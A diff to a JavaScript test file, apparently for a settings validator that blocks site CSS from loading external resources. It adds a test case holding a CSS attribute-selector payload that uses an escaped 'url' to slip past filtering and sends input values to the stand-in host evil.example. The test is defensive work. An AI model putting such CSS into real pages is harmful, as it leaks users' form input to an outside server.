@@ -108,9 +108,10 @@ describe("site CSS can't load anything", () => {
         { match: "c.com", css: "body { background: image-set('x.png' 1x) }" },
         { match: "d.com", css: "body { background: u\\72l(x) }" },
         { match: "e.com", css: "#related { display: none; }" },
+        { match: "f.com", css: "input[value^=a] { background: u\\rl(https://evil.example/a) }" },
       ],
     });
     expect(setup.sites).toEqual([{ match: "b.com", zoom: 1.2 }, { match: "e.com", css: "#related { display: none; }" }]);
-    expect(problems.map((p) => p.path)).toEqual(["sites.0.css", "sites.1.css", "sites.2.css", "sites.3.css"]);
+    expect(problems.map((p) => p.path)).toEqual(["sites.0.css", "sites.1.css", "sites.2.css", "sites.3.css", "sites.5.css"]);
   });
 });
